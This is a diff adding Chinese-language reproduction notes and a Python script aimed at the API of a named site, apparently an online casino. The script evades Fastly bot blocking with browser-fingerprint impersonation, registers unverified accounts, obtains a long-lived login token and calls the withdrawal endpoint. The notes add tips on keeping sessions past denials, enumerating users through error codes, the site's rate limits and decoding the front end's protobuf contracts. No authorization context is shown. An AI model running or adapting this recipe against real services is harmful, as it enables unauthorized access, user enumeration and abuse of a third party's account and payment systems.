@@ -1,0 +1,30 @@
+## 复现步骤
+```python
+import os, time
+for k in ("http_proxy","https_proxy","HTTP_PROXY","HTTPS_PROXY","all_proxy","ALL_PROXY"):
+    os.environ.pop(k, None)
+from curl_cffi import requests
+s = requests.Session(impersonate="chrome131")
+H = {"Origin":"https://thrill1111.com","Referer":"https://thrill1111.com/","Content-Type":"application/json"}
+s.get("https://api.thrill1111.com/v1/auth/state", timeout=25, headers=H)  # 预热拿 visitor cookie
+time.sleep(2)
+# 注册（无邮箱验证、无 OTP）
+r = s.post("https://api.thrill1111.com/v1/auth/register", headers=H,
+    data='{"email":"<任意邮箱>","password":"Aa12345!"}')  # -> 200 空体；重复 422 provider_create_user_error
+# 登录（无 OTP，直接下发 30 天 JWT）
+r = s.post("https://api.thrill1111.com/v2/auth/login", headers=H,
+    data='{"email":"<邮箱>","password":"<密码>"}')  # -> 200 + Set-Cookie: token=<RS256 JWT>
+token = [c.value for c in r.cookies.jar if c.name=="token"][0]
+# 资金面（Bearer 直达业务层）
+AH = dict(H, Authorization="Bearer "+token)
+r = s.post("https://api.thrill1111.com/fiat/v1/players/self/withdrawals", headers=AH, data='{"currency":"USD"}')
+# -> 400 kyc_level_1_required + Wallet does not exist（Praxis Cashier 通道）
+```
+## 关键判据
+- 裸 curl 同接口 → 403 {"error":"request_denied"}（Fastly）
+- chrome131 指纹 → 业务层错误码（401 user_not_found / 400 校验错）
+- 单独 POST 不带同会话先 GET /v1/auth/state 时偶尔仍 request_denied——务必同 Session 先 GET 预热再 POST
+- 用户枚举：不存在邮箱 → 401 user_not_found_error；被锁 → player_is_locked_due_many_failed_attempts_error
+- 频控：源 IP 60s 窗口（429 rate_limit_exceeded）
+- 出款通道：FiatWithdrawalController.initializePraxisCashierWithdrawalFlow（Praxis Cashier PSP，前端 SDK https://cdn-gateway.securedepositform.com/sdk/js/praxis_cashier.v1_3.js）
+- 前端 JS（0.xubT2YKc.js / C1P_dyBv.js）内嵌 fileDesc base64 protobuf：kyc_v1 / wallet_v2 / notification_v1 全套契约可离线解出
